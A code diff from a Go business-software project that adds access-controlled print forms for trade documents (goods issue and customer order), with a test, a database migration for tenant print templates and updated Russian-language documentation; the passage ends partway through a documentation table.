@@ -1,0 +1,3569 @@
+diff --git a/configurations/automotive/content/configuration_test.go b/configurations/automotive/content/configuration_test.go
+index 5b2cc4d4..9dec1751 100644
+--- a/configurations/automotive/content/configuration_test.go
++++ b/configurations/automotive/content/configuration_test.go
+@@ -16,11 +16,11 @@ func TestAutomotiveKeepsTheConfigurationContract(t *testing.T) {
+ 	t.Parallel()
+ 	cfg := content.Automotive()
+ 	require.Equal(t, "11.0.0", cfg.APIVersion())
+-	require.Equal(t, "11.4.0", cfg.Base().APIVersion())
++	require.Equal(t, "11.7.0", cfg.Base().APIVersion())
+ 	require.Equal(t, "6.0.0", cfg.BaseVersion())
+ 	base, ok := cfg.Base().(configuration.Versioned)
+ 	require.True(t, ok)
+-	require.Equal(t, "6.1.0", base.Version())
++	require.Equal(t, "6.2.0", base.Version())
+ 	_, err := configuration.Assemble(cfg)
+ 	require.NoError(t, err)
+ 	sdktest.Check(t, cfg)
+diff --git a/configurations/trade/content/configuration.go b/configurations/trade/content/configuration.go
+index a7161062..8533f667 100644
+--- a/configurations/trade/content/configuration.go
++++ b/configurations/trade/content/configuration.go
+@@ -28,7 +28,7 @@ import (
+ const Name = "trade"
+ 
+ // Version is the version of the configuration add-ons are built for.
+-const Version = "6.1.0"
++const Version = "6.2.0"
+ 
+ // Trade returns the base configuration «Торговля и сервис».
+ func Trade() configuration.Configuration { return trade{} }
+@@ -41,7 +41,7 @@ func (trade) Name() string { return Name }
+ func (trade) Version() string { return Version }
+ 
+ // APIVersion declares the platform SDK version used by Trade.
+-func (trade) APIVersion() string { return "11.4.0" }
++func (trade) APIVersion() string { return "11.7.0" }
+ 
+ func (trade) Register(reg *registry.Registry) { register(reg) }
+ 
+diff --git a/configurations/trade/content/configuration_test.go b/configurations/trade/content/configuration_test.go
+index c13cd944..6529ab83 100644
+--- a/configurations/trade/content/configuration_test.go
++++ b/configurations/trade/content/configuration_test.go
+@@ -13,7 +13,7 @@ import (
+ func TestTradeKeepsTheConfigurationContract(t *testing.T) {
+ 	t.Parallel()
+ 	cfg := content.Trade()
+-	require.Equal(t, "11.4.0", cfg.APIVersion())
+-	require.Equal(t, "6.1.0", cfg.(configuration.Versioned).Version())
++	require.Equal(t, "11.7.0", cfg.APIVersion())
++	require.Equal(t, "6.2.0", cfg.(configuration.Versioned).Version())
+ 	sdktest.Check(t, cfg)
+ }
+diff --git a/configurations/trade/content/print_integration_test.go b/configurations/trade/content/print_integration_test.go
+new file mode 100644
+index 00000000..f22cfe3f
+--- /dev/null
++++ b/configurations/trade/content/print_integration_test.go
+@@ -0,0 +1,108 @@
++//go:build integration
++
++package content_test
++
++import (
++	"net/http"
++	"net/http/httptest"
++	"strings"
++	"testing"
++
++	"github.com/gin-gonic/gin"
++	"github.com/stretchr/testify/require"
++
++	"github.com/alex-bogatiuk/metapus/configurations/trade/domain/documents/customer_order"
++	"github.com/alex-bogatiuk/metapus/configurations/trade/domain/documents/goods_issue"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/appctx"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/http/middleware"
++	v1 "github.com/alex-bogatiuk/metapus/pkg/sdk/http/v1"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/printing"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/printing/render"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/readaccess"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/security"
++)
++
++// The trade documents print their own forms: names read as the reader may,
++// exact money in the document's currency, the total and the signatures.
++func TestTradeDocumentsPrint(t *testing.T) {
++	f := newStockFixture(t)
++	gin.SetMode(gin.TestMode)
++	deps, reads := f.documentDeps(t)
++	deps.PrintRegistry = printing.NewPrintFormRegistry()
++	renderer, err := render.NewRenderer()
++	require.NoError(t, err)
++	deps.PrintRenderer = renderer
++	router := gin.New()
++	router.Use(func(c *gin.Context) {
++		ctx := c.Request.Context()
++		c.Request = c.Request.WithContext(readaccess.WithService(ctx, reads))
++		set := map[string]struct{}{}
++		for _, permission := range appctx.GetUser(ctx).Permissions {
++			set[permission] = struct{}{}
++		}
++		c.Set("permissions_set", set)
++		c.Next()
++	}, middleware.ErrorHandler())
++	for _, document := range f.reg.Documents() {
++		if provider, ok := document.(interface {
++			PrintForms() []printing.PrintFormDef
++		}); ok {
++			for _, form := range provider.PrintForms() {
++				deps.PrintRegistry.Register(document.EntityDefinition().Key, form)
++			}
++		}
++	}
++	for _, document := range f.reg.Documents() {
++		v1.RegisterDocumentRoutes(router.Group("/document/"+document.RoutePrefix()), document.Build(deps),
++			document.Permission(), document.(v1.DocumentCapabilitiesProvider).DocumentCapabilities())
++	}
++
++	body := f.documentBody(customer_order.Definition, "ЗК-777")
++	body["organizationId"] = f.organization
++	body["goods"] = []map[string]any{
++		{"itemId": f.oil, "quantity": 2, "price": "100000", "amount": "200000"},
++		{"itemId": f.oil, "quantity": 1.5, "price": "300000", "amount": "450000"},
++	}
++	order := callDocument(t, router, f.ctx, http.MethodPost, documentPath(customer_order.Definition), body, http.StatusCreated)
++
++	forms := callList(t, router, f, documentPath(goods_issue.Definition)+"/print-forms")
++	require.Contains(t, forms, `"label":"Расходная накладная"`)
++
++	req := httptest.NewRequestWithContext(f.ctx, http.MethodGet, documentPath(customer_order.Definition)+"/"+order["id"].(string)+"/print", nil)
++	rec := httptest.NewRecorder()
++	router.ServeHTTP(rec, req)
++	require.Equal(t, http.StatusOK, rec.Code, rec.Body.String())
++	page := rec.Body.String()
++	for _, want := range []string{
++		"Заказ покупателя", "№ ЗК-777 от 25.11.2026", "Организация А", "Дистрибьютор", "Основной склад",
++		"Масло 5W-30", "<td class=\"money\">1,5</td>", "1\u00a0000,00", "4\u00a0500,00", "6\u00a0500,00 RUB", "Менеджер", "Покупатель",
++	} {
++		require.Contains(t, page, want)
++	}
++	require.NotContains(t, page, "скрыто")
++
++	// A reader without the warehouse and the line amounts sees them hidden,
++	// and no total made of what they may not see.
++	restricted := withSecurityProfile(f.documentUser(customer_order.Definition), nil, map[string]*security.FieldPolicy{"customer_order:read": {
++		AllowedFields: []string{"*", "-warehouse_id"}, TableParts: map[string][]string{"goods": {"*", "-amount"}},
++	}})
++	req = httptest.NewRequestWithContext(restricted, http.MethodGet, documentPath(customer_order.Definition)+"/"+order["id"].(string)+"/print", nil)
++	rec = httptest.NewRecorder()
++	router.ServeHTTP(rec, req)
++	require.Equal(t, http.StatusOK, rec.Code, rec.Body.String())
++	page = rec.Body.String()
++	require.NotContains(t, page, "Основной склад")
++	require.NotContains(t, page, "4\u00a0500,00")
++	require.NotContains(t, page, "6\u00a0500,00")
++	require.Contains(t, page, "1\u00a0000,00", "the price stays")
++	require.Equal(t, 4, strings.Count(page, "скрыто"), "the warehouse, two amounts and the total")
++}
++
++func callList(t *testing.T, router *gin.Engine, f *stockFixture, path string) string {
++	t.Helper()
++	req := httptest.NewRequestWithContext(f.ctx, http.MethodGet, path, nil)
++	rec := httptest.NewRecorder()
++	router.ServeHTTP(rec, req)
++	require.Equal(t, http.StatusOK, rec.Code, rec.Body.String())
++	return strings.TrimSpace(rec.Body.String())
++}
+diff --git a/configurations/trade/content/register.go b/configurations/trade/content/register.go
+index 9dbaee55..aeb9be2d 100644
+--- a/configurations/trade/content/register.go
++++ b/configurations/trade/content/register.go
+@@ -24,6 +24,7 @@ import (
+ 	"github.com/alex-bogatiuk/metapus/configurations/trade/domain/registers/stock"
+ 	"github.com/alex-bogatiuk/metapus/configurations/trade/domain/registers/supplier_settlements"
+ 	"github.com/alex-bogatiuk/metapus/configurations/trade/domain/registers/warehouse_stock"
++	"github.com/alex-bogatiuk/metapus/configurations/trade/infrastructure/printforms"
+ 	"github.com/alex-bogatiuk/metapus/configurations/trade/infrastructure/storage/postgres/contract_trade_repo"
+ 	"github.com/alex-bogatiuk/metapus/configurations/trade/infrastructure/storage/postgres/customer_order_repo"
+ 	"github.com/alex-bogatiuk/metapus/configurations/trade/infrastructure/storage/postgres/goods_issue_repo"
+@@ -88,7 +89,7 @@ func register(reg *registry.Registry) {
+ 	prices := registry.DeclarePoint[pricing.LinePricer](reg, LinePrices, pricing.RegisterPrices{})
+ 	reg.RegisterDocument(customerOrderRegistration{registry.Document[customer_order.CustomerOrder](registry.Presentation{
+ 		Singular: "Заказ покупателя", Plural: "Заказы покупателей", NewLabel: "Новый заказ покупателя", Genitive: "заказ покупателя",
+-	}).Configure(func(s *domain.BaseDocumentService[*customer_order.CustomerOrder]) {
++	}).Print(printforms.CustomerOrder, printforms.CustomerOrderForm).Configure(func(s *domain.BaseDocumentService[*customer_order.CustomerOrder]) {
+ 		// Settlement validation locks the contract before ApplyContractPriceType
+ 		// reads its extension. BeforeSave then checks the price type and fills lines.
+ 		configureSettlementHooks(s, settlement_parties_repo.Reader{})
+@@ -110,7 +111,7 @@ func register(reg *registry.Registry) {
+ 	})})
+ 	reg.RegisterDocument(goodsIssueRegistration{registry.Document[goods_issue.GoodsIssue](registry.Presentation{
+ 		Singular: "Расходная накладная", Plural: "Расходные накладные", NewLabel: "Новая расходная накладная", Genitive: "расходную накладную",
+-	}).Configure(func(s *domain.BaseDocumentService[*goods_issue.GoodsIssue]) {
++	}).Print(printforms.GoodsIssue, printforms.GoodsIssueForm).Configure(func(s *domain.BaseDocumentService[*goods_issue.GoodsIssue]) {
+ 		configureSettlementHooks(s, settlement_parties_repo.Reader{})
+ 		pick := goods_issue.PickOrderLines(orderLineReaders{}, goods_issue_repo.StoredLines{})
+ 		s.GetHooks().OnBeforeCreate(pick)
+diff --git a/configurations/trade/infrastructure/printforms/printforms.go b/configurations/trade/infrastructure/printforms/printforms.go
+new file mode 100644
+index 00000000..f65baa76
+--- /dev/null
++++ b/configurations/trade/infrastructure/printforms/printforms.go
+@@ -0,0 +1,256 @@
++// Package printforms fills the print forms of the trade documents: the goods
++// issue and the customer order. A form shows what its reader may read: the
++// document's fields by the read policy, referenced entities through readaccess.
++package printforms
++
++import (
++	"context"
++	"net/http"
++	"strconv"
++	"strings"
++	"time"
++
++	"github.com/alex-bogatiuk/metapus/configurations/trade/domain/documents/customer_order"
++	"github.com/alex-bogatiuk/metapus/configurations/trade/domain/documents/goods_issue"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/apperror"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/id"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/postgres"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/printing"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/printing/render"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/readaccess"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/security"
++	"github.com/alex-bogatiuk/metapus/pkg/sdk/types"
++)
++
++const (
++	hidden = "скрыто"
++	notSet = "—"
++)
++
++// GoodsIssueForm is the goods issue's printed form.
++var GoodsIssueForm = printing.PrintFormDef{
++	Name: "standard", Label: "Расходная накладная", Template: printing.TableTemplate, PaperSize: "A4", Category: printing.CategoryStandard,
++}
++
++// CustomerOrderForm is the customer order's printed form.
++var CustomerOrderForm = printing.PrintFormDef{
++	Name: "standard", Label: "Заказ покупателя", Template: printing.TableTemplate, PaperSize: "A4", Category: printing.CategoryStandard,
++}
++
++// GoodsIssue fills the goods issue's form.
++func GoodsIssue(ctx context.Context, doc *goods_issue.GoodsIssue, policy *security.FieldPolicy) (*printing.PrintData, error) {
++	lines := make([]line, len(doc.Goods))
++	for i, l := range doc.Goods {
++		lines[i] = line{item: l.ItemID, quantity: l.Quantity, price: l.Price, amount: l.Amount}
++	}
++	return fill(ctx, policy, header{
++		title: GoodsIssueForm.Label, number: doc.Number, date: doc.Date,
++		organization: doc.OrganizationID, customer: &doc.CustomerID, payer: doc.PayerID,
++		contract: doc.ContractID, warehouse: &doc.WarehouseID, currency: doc.CurrencyID,
++		signatures: []string{"Отпустил", "Получил"},
++	}, lines)
++}
++
++// CustomerOrder fills the customer order's form.
++func CustomerOrder(ctx context.Context, doc *customer_order.CustomerOrder, policy *security.FieldPolicy) (*printing.PrintData, error) {
++	lines := make([]line, len(doc.Goods))
++	for i, l := range doc.Goods {
++		lines[i] = line{item: l.ItemID, quantity: l.Quantity, price: l.Price, amount: l.Amount}
++	}
++	return fill(ctx, policy, header{
++		title: CustomerOrderForm.Label, number: doc.Number, date: doc.Date,
++		organization: doc.OrganizationID, customer: &doc.CustomerID, payer: doc.PayerID,
++		contract: doc.ContractID, warehouse: &doc.WarehouseID, currency: doc.CurrencyID,
++		signatures: []string{"Менеджер", "Покупатель"},
++	}, lines)
++}
++
++type header struct {
++	title, number                           string
++	date                                    time.Time
++	organization, customer, payer, contract *id.ID
++	warehouse                               *id.ID
++	currency                                id.ID
++	signatures                              []string
++}
++
++type line struct {
++	item          id.ID
++	quantity      types.Quantity
++	price, amount types.MinorUnits
++}
++
++func fill(ctx context.Context, policy *security.FieldPolicy, h header, lines []line) (*printing.PrintData, error) {
++	reads, ok := readaccess.FromContext(ctx)
++	if !ok {
++		return nil, apperror.NewForbidden("authorized reference reader is unavailable")
++	}
++	visible := func(column string) bool { return policy == nil || policy.IsFieldAllowed(column) }
++	lineVisible := func(column string) bool { return policy == nil || policy.IsTablePartFieldAllowed("goods", column) }
++
++	names, err := referenceNames(ctx, reads, visible, h, lines, lineVisible("item_id"))
++	if err != nil {
++		return nil, err
++	}
++	location, err := postgres.TenantLocation(ctx)
++	if err != nil {
++		return nil, err
++	}
++	units, err := postgres.CurrencyUnits(ctx, []id.ID{h.currency})
++	if err != nil {
++		return nil, err
++	}
++	unit, scaled := units[h.currency]
++	scaled = scaled && visible("currency_id")
++	money := func(allowed bool, v types.MinorUnits) string {
++		switch {
++		case !allowed:
++			return hidden
++		case !scaled:
++			return strconv.FormatInt(v.MinorUnitsValue(), 10) + " мин. ед."
++		default:
++			return render.FormatMoney(v, unit.DecimalPlaces)
++		}
++	}
++
++	subtitle := "№ " + text(visible("number"), h.number)
++	if visible("date") && !h.date.IsZero() {
++		subtitle += " от " + h.date.In(location).Format("02.01.2006")
++	}
++	ref := func(column string, ref *id.ID) string {
++		if !visible(column) {
++			return hidden
++		}
++		if ref == nil || id.IsNil(*ref) {
++			return notSet
++		}
++		name, ok := names[*ref]
++		if !ok {
++			return hidden
++		}
++		return text(true, name)
++	}
++	headerRows := [][]printing.PrintHeaderField{
++		{{Label: "Организация", Value: ref("organization_id", h.organization)}, {Label: "Покупатель", Value: ref("customer_id", h.customer)}},
++		{{Label: "Склад", Value: ref("warehouse_id", h.warehouse)}, {Label: "Договор", Value: ref("contract_id", h.contract)}},
++	}
++	if h.payer != nil && !id.IsNil(*h.payer) {
++		headerRows = append(headerRows, []printing.PrintHeaderField{{Label: "Плательщик", Value: ref("payer_id", h.payer)}})
++	}
++
++	rows := make([]printing.PrintTableRow, len(lines))
++	var total int64
++	totalKnown := lineVisible("amount")
++	for i, l := range lines {
++		item := hidden
++		if lineVisible("item_id") {
++			if name, ok := names[l.item]; ok {
++				item = text(true, name)
++			}
++		}
++		quantity := hidden
++		if lineVisible("quantity") {
++			quantity = formatQuantity(l.quantity)
++		}
++		rows[i] = printing.PrintTableRow{Values: []string{
++			strconv.Itoa(i + 1), item, quantity, money(lineVisible("price"), l.price), money(lineVisible("amount"), l.amount),
++		}}
++		if totalKnown {
++			if total, err = types.CheckedAddInt64(total, l.amount.MinorUnitsValue()); err != nil {
++				return nil, apperror.NewValidation("Сумма документа слишком велика для печати")
++			}
++		}
++	}
++	totalText := hidden
++	if totalKnown {
++		totalText = money(true, types.MinorUnits(total))
++		if scaled {
++			totalText += " " + unit.Code
++		}
++	}
++	return &printing.PrintData{
++		FormLabel: h.title,
++		Table: &printing.PrintTable{
++			Title: h.title, Subtitle: subtitle, HeaderRows: headerRows,
++			Columns:        []string{"№", "Номенклатура", "Количество", "Цена", "Сумма"},
++			Rows:           rows,
++			Totals:         []printing.PrintTotalLine{{Label: "Итого", Value: totalText, Grand: true}},
++			SignatureBlock: printing.HorizontalSignatures(h.signatures...),
++		},
++	}, nil
++}
++
++// referenceNames reads the names of the entities the form shows, each table
++// once, as the reader may: a reference they may not read stays without name.
++func referenceNames(ctx context.Context, reads *readaccess.Service, visible func(string) bool, h header, lines []line, itemsVisible bool) (map[id.ID]string, error) {
++	byTable := map[string][]id.ID{}
++	add := func(table, column string, ref *id.ID) {
++		if ref != nil && !id.IsNil(*ref) && visible(column) {
++			byTable[table] = append(byTable[table], *ref)
++		}
++	}
++	add("cat_organizations", "organization_id", h.organization)
++	add("cat_counterparties", "customer_id", h.customer)
++	add("cat_counterparties", "payer_id", h.payer)
++	add("cat_contracts", "contract_id", h.contract)
++	add("cat_warehouses", "warehouse_id", h.warehouse)
++	if itemsVisible {
++		for _, l := range lines {
++			if !id.IsNil(l.item) {
++				byTable["cat_items"] = append(byTable["cat_items"], l.item)
++			}
++		}
++	}
++	names := map[id.ID]string{}
++	for table, ids := range byTable {
++		rows, err := reads.ReadIDs(ctx, table, unique(ids))
++		if err != nil {
++			if apperror.GetHTTPStatus(err) == http.StatusForbidden {
++				continue
++			}
++			return nil, err
++		}
++		for _, row := range rows {
++			if name, ok := row.Fields["name"].(string); ok {
++				names[row.ID] = name
++			}
++		}
++	}
++	return names, nil
++}
++
++func unique(ids []id.ID) []id.ID {
++	seen := make(map[id.ID]bool, len(ids))
++	out := ids[:0:0]
++	for _, v := range ids {
++		if !seen[v] {
++			seen[v] = true
++			out = append(out, v)
++		}
++	}
++	return out
++}
++
++func text(allowed bool, value string) string {
++	switch {
++	case !allowed:
++		return hidden
++	case value == "":
++		return notSet
++	default:
++		return value
++	}
++}
++
++// formatQuantity writes a quantity without trailing zeros: 2, 1,5, 0,125.
++func formatQuantity(q types.Quantity) string {
++	s := q.String()
++	if whole, fraction, ok := strings.Cut(s, "."); ok {
++		fraction = strings.TrimRight(fraction, "0")
++		if fraction == "" {
++			return whole
++		}
++		return whole + "," + fraction
++	}
++	return s
++}
+diff --git a/db/migrations/00012_print_templates.sql b/db/migrations/00012_print_templates.sql
+new file mode 100644
+index 00000000..4d0ae48d
+--- /dev/null
++++ b/db/migrations/00012_print_templates.sql
+@@ -0,0 +1,23 @@
++-- +goose Up
++-- +goose StatementBegin
++SELECT pg_advisory_xact_lock(hashtext('metapus_migrations'));
++
++-- A tenant's own templates of registered print forms. The built-in templates
++-- stay in the binary; a row here replaces one form's page in HTML and PDF,
++-- and deleting it brings the built-in page back.
++CREATE TABLE sys_print_templates (
++    entity_key TEXT NOT NULL CHECK (entity_key <> ''),
++    form_name TEXT NOT NULL CHECK (form_name <> ''),
++    body TEXT NOT NULL CHECK (octet_length(body) BETWEEN 1 AND 65536),
++    version INTEGER NOT NULL CHECK (version > 0),
++    updated_by UUID,
++    updated_at TIMESTAMPTZ NOT NULL,
++    PRIMARY KEY (entity_key, form_name)
++);
++-- +goose StatementEnd
++
++-- +goose Down
++-- +goose StatementBegin
++SELECT pg_advisory_xact_lock(hashtext('metapus_migrations'));
++DROP TABLE sys_print_templates;
++-- +goose StatementEnd
+diff --git a/db/migrations/README.md b/db/migrations/README.md
+index 18421e5b..cf343cac 100644
+--- a/db/migrations/README.md
++++ b/db/migrations/README.md
+@@ -46,6 +46,8 @@
+ | `00008_sequence_boundaries.sql` | `sys_sequence_boundaries`: границы последовательностей документов (перепроведение закрытий периода) |
+ | `00009_idempotency_archive_index.sql` | Частичный индекс для архивации завершённых команд в `sys_idempotency` |
+ | `00010_functional_options.sql` | Значения функциональных опций тенанта в `sys_functional_options` |
++| `00011_operations.sql` | Фоновые операции, их ошибки и временные файлы (`sys_operations`, `sys_temporary_files`) |
++| `00012_print_templates.sql` | `sys_print_templates`: собственные шаблоны печатных форм тенанта |
+ | `configuration/crypto/00001_crypto_core.sql` | Сети, токены, кошельки, инвойсы, платежи, payment links, watcher, наблюдения, funding, wallet pool, вебхуки мерчантов, финансовые регистры; права и FLS криптосущностей; провайдеры интеграций конфигурации |
+ | `configuration/crypto/00002_crypto_outbound.sql` | Выводы, sweep, treasury, signing, approvals и signing jobs, native funding, аренда ресурсов, сверка и инциденты |
+ | `configuration/crypto/00003_crypto_aml.sql` | AML |
+diff --git a/docs/sdk/CHANGELOG.md b/docs/sdk/CHANGELOG.md
+index 6b842fcf..dd980d2b 100644
+--- a/docs/sdk/CHANGELOG.md
++++ b/docs/sdk/CHANGELOG.md
+@@ -2,6 +2,10 @@
+ 
+ Каждое изменение `pkg/sdk` записывается здесь вместе с новой `sdk.APIVersion` ([правила](README.md#версионирование)).
+ 
++## 11.7.0 — 2026-12-21
++
++- `AutoDocument.Print(build, forms...)` даёт декларативному документу [печатные формы](../systems/printing-system.md): маршруты печати, кнопку на форме и собственный шаблон тенанта. `registry.PrintDataBuilder[PT]` заполняет форму из проекции чтения документа. Для форм: `printing.HorizontalSignatures` и `printing.PrintSignatureBlock`, `render.FormatMoney`, `types.CheckedAddInt64`, `postgres.CurrencyUnits` (код и знаки после запятой валют) и `postgres.TenantLocation` (часовой пояс тенанта, по которому называется день документа). «Торговля» 6.2.0 требует SDK 11.7.0: печатают расходная накладная и заказ покупателя.
++
+ ## 11.4.0 — 2026-12-21
+ 
+ - `accumulation.Register.Control(check)` даёт регистру своё правило о том, что оставляет проведение: проверка идёт в транзакции проведения и отмены проведения после записи регистров, при взятых блокировках комбинаций, с документом и строками остатков ([контроль](../systems/posting-engine.md#свой-контроль-регистра)). «Торговля» 6.1.0 требует SDK 11.4.0: так закрытый заказ не получает обратно ожидание и резерв.
+diff --git a/docs/systems/extension-api.md b/docs/systems/extension-api.md
+index c1258f3c..a059cbd0 100644
+--- a/docs/systems/extension-api.md
++++ b/docs/systems/extension-api.md
+@@ -254,7 +254,7 @@ Enter, Tab, ↑/↓ применяют число и переходят к со
+ 
+ Регистрации выполняются при загрузке модуля `app/configuration.ts`, поэтому платформа читает реестры при рендере, а не при загрузке своих модулей. Хранилища конфигурации, сохраняемые в `localStorage`, называются с префиксом `SCOPED_STORAGE_PREFIX` (`metapus-scoped-`): платформа очищает их при смене пользователя, даже если модуль ещё не загружен.
+ 
+-Печатные формы документ конфигурации объявляет через `v1.PrintFormsProvider`; типы областей команд (`command.Metadata.ScopeType`) и маршрутов контрактов — открытые идентификаторы, конфигурация добавляет свои (`merchant`, `portal`) без правок ядра. Состояние раскрытых секций интерфейса хранится в `interface.expandedSections` под ключом, который выбирает UI.
++Печатные формы декларативный документ объявляет вызовом `registry.Document[...](...).Print(builder, form...)`, документ со своим handler — через `v1.PrintFormsProvider` ([печатные формы](printing-system.md#2-подключение-к-документу)); администратор тенанта может заменить страницу формы своим шаблоном; типы областей команд (`command.Metadata.ScopeType`) и маршрутов контрактов — открытые идентификаторы, конфигурация добавляет свои (`merchant`, `portal`) без правок ядра. Состояние раскрытых секций интерфейса хранится в `interface.expandedSections` под ключом, который выбирает UI.
+ 
+ Коды ошибок конфигурации объявляются рядом с её доменом и собираются из `apperror.AppError`; `core/apperror` хранит только платформенные коды. Например, `WALLET_POOL_EXHAUSTED` объявлен в `catalogs/wallet`, `CRYPTO_NETWORK_UNAVAILABLE` в `catalogs/blockchain_network`. Подсказку `details.retryAfterSeconds` любой ошибки `ErrorHandler` выставляет в заголовок `Retry-After`.
+ 
+diff --git a/docs/systems/printing-system.md b/docs/systems/printing-system.md
+index ddde8084..61005c5f 100644
+--- a/docs/systems/printing-system.md
++++ b/docs/systems/printing-system.md
+@@ -1,6 +1,6 @@
+ # Система печатных форм (Printing System)
+ 
+-> **TL;DR:** Code is Metadata. Печатные формы объявляет регистрация документа, а рендерятся они `.gohtml`-шаблонами платформы. Документ получает печать, когда объявляет capability `printForms`, перечисляет формы через `v1.PrintFormsProvider` и его handler реализует `Print`/`ListPrintForms`. Сейчас печать есть у `crypto_invoice`.
++> **TL;DR:** Code is Metadata. Печатные формы объявляет регистрация документа, а рендерятся они `.gohtml`-шаблонами платформы. Декларативный документ получает печать вызовом `AutoDocument.Print(build, forms...)`, документ со своим handler — capability `printForms`, `v1.PrintFormsProvider` и методы `Print`/`ListPrintForms`. Печать есть у `crypto_invoice`, у расходной накладной и заказа покупателя «Торговли». Администратор тенанта может заменить страницу формы [своим шаблоном](#7-свой-шаблон-тенанта).
+ 
+ > **Тип:** Concept
+ > **Аудитория:** Developer
+@@ -9,7 +9,7 @@
+ 
+ ## 1. Архитектура: Code is Metadata
+ 
+-Печатные формы не хранятся в базе данных. Регистрация документа возвращает их из `PrintForms()`, а роутер при старте собирает их в реестр (`internal/domain/printing/registry.go`) под ключом определения документа. Платформа сама форм не регистрирует. Это даёт строгую типизацию, версионирование через Git и защищает от поломок при миграциях БД.
++Встроенные печатные формы не хранятся в базе данных. Регистрация документа возвращает их из `PrintForms()`, а роутер при старте собирает их в реестр (`internal/domain/printing/registry.go`) под ключом определения документа. Платформа сама форм не регистрирует. Это даёт строгую типизацию, версионирование через Git и защищает от поломок при миграциях БД.
+ 
+ ### Определение формы
+ Каждая форма (`PrintFormDef`) привязывается к ключу документа и имеет:
+@@ -20,6 +20,8 @@
+ 
+ ## 2. Подключение к документу
+ 
++Декларативный документ (`registry.Document`) подключает печать одной строкой: `.Print(builder, form...)`. Первая форма — форма по умолчанию; `registry.PrintDataBuilder[PT]` заполняет любую из них. Так подключены формы «Торговли» (`configurations/trade/infrastructure/printforms`). Документ со своим handler подключает печать по таблице.
++
+ | Шаг | Где |
+ |---|---|
+ | Capability `PrintForms: true` | `DocumentCapabilities()` регистрации, например `configurations/crypto/content/entity_contracts.go`. Флаг включает маршруты `GET /print-forms`, `GET /:id/print`, их HTTP-контракты и `capabilities.printForms` в метаданных |
+@@ -37,6 +39,7 @@
+ - **Связанные сущности** (мерчант, токен, сеть, кошелёк) читаются только через `readaccess.Service`: проверяются право чтения, RLS, CEL-правила и FLS целевой сущности. Запрещённая ссылка показывается как «скрыто» и не прерывает форму. Без `readaccess` в контексте печать возвращает `403`.
+ - **Суммы crypto:** `printing.FormatRawUnits` переводит `RawAmount` по `decimalPlaces` токена точно, без float. Если масштаб токена недоступен, печатаются сырые единицы с пометкой «мин. ед.» — масштаб не угадывается.
+ - **Шаблоны** — `html/template`: значения экранируются; активного содержимого (`onclick`, скриптов) в формах нет.
++- **Политика страницы.** Каждая печатная страница начинается с `Content-Security-Policy` в своём `<head>` (`printing.PrintCSP`): без сети, скриптов, фреймов и форм, стили и изображения только встроенные. Политика внутри документа действует и в `srcdoc`-фрейме кнопки печати и предпросмотра, куда заголовок ответа не доходит. HTML-ответ печати несёт ту же политику заголовком с `sandbox`.
+ 
+ ## 4. Форматы вывода
+ 
+@@ -44,28 +47,68 @@
+ 2. **PDF:** HTML передаётся через domain-порт `PDFRenderer` внутреннему сервису с Chromium (`PDF_RENDERER_URL`). Основной server остаётся distroless. Sandbox, ограничения и smoke-test описаны в [руководстве renderer](../../deployments/pdf-renderer/README.md). Недоступный сервис даёт `503 PDF_RENDERER_UNAVAILABLE`; HTML и DOCX работают независимо.
+ 3. **DOCX:** `godocx` строит документ из той же `PrintData.Table` (`internal/infrastructure/printing/docx_renderer.go`), поэтому содержимое совпадает с HTML.
+ 
+-## 5. Форма `crypto_invoice`
++## 5. Формы документов
++
++### `crypto_invoice`
+ 
+ - **Заголовок:** «Инвойс», «№ <номер> от <дата>».
+ - **Реквизиты:** мерчант, статус (подпись из `metadata.EnumLabel`), сеть, токен, адрес для оплаты, срок действия, требуемые подтверждения. Если заданы — номер заказа, внешний ID, описание, моменты оплаты, подтверждения, завершения и отзыва (UTC).
+ - **Таблица:** получено, подтверждено, зачислено, переплата (если она положительна или скрыта).
+ - **Итог:** «Сумма к оплате» = ожидаемая сумма.
+ 
++### Расходная накладная и заказ покупателя
++
++Заголовок — название формы и «№ <номер> от <дата>»; дата — день документа в часовом поясе тенанта (`postgres.TenantLocation`). Реквизиты: организация, покупатель, склад, договор, плательщик (если задан). Таблица: №, номенклатура, количество (без лишних нулей), цена, сумма. Итог — сумма строк с проверкой переполнения и кодом валюты; суммы точные, по знакам после запятой валюты (`postgres.CurrencyUnits`). Подписи: «Отпустил» и «Получил» у накладной, «Менеджер» и «Покупатель» у заказа. Поля, которые читателю не видны, и ссылки, которые он не может прочитать через `readaccess`, печатаются как «скрыто».
++
+ ## 6. Frontend
+ 
+ `AutoForm` показывает `PrintMenuButton` в слоте `printMenu` у `FormToolbar`, только если `capabilities.printForms === true` и документ сохранён. Кнопка загружает формы через `GET /api/v1/document/{routePrefix}/print-forms` (`usePrintForms`, кэш на сессию) и предлагает 🖨 HTML, 📄 PDF, 📃 DOCX. Тип `PrintFormSummary` — алиас сгенерированного контракта.
+ 
+-## 7. Файловая карта
++## 7. Свой шаблон тенанта
++
++Администратор системы (роль, не выданное право `system:admin`) открывает «Управление → Шаблоны печатных форм» (`/admin/print-templates`). Свой шаблон заменяет страницу одной формы в HTML и PDF для всех пользователей тенанта; DOCX строится из той же `PrintData.Table` и остаётся стандартным. Шаблоны лежат в `sys_print_templates` базы тенанта (миграция `00012`), без строки форма печатается встроенным шаблоном.
++
++**API** (`/api/v1/system/print-templates`, `RequireSystemAdmin`):
++
++| Маршрут | Что делает |
++|---|---|
++| `GET /` | Все зарегистрированные формы: документ, форма, есть ли свой шаблон, его версия и время изменения |
++| `GET /:entityKey/:formName` | Форма и текст для правки: свой шаблон или встроенная страница, записанная шаблоном (`{{template "styles"}}` и `{{template "table_form" .}}`) |
++| `PUT /:entityKey/:formName` | Сохраняет шаблон вместо версии `version` (0 — шаблона ещё нет). Другая версия — `409`. Подтверждение входа `system.print_templates.write` |
++| `POST /:entityKey/:formName/reset` | Удаляет шаблон версии `version`, форма снова стандартная. То же подтверждение |
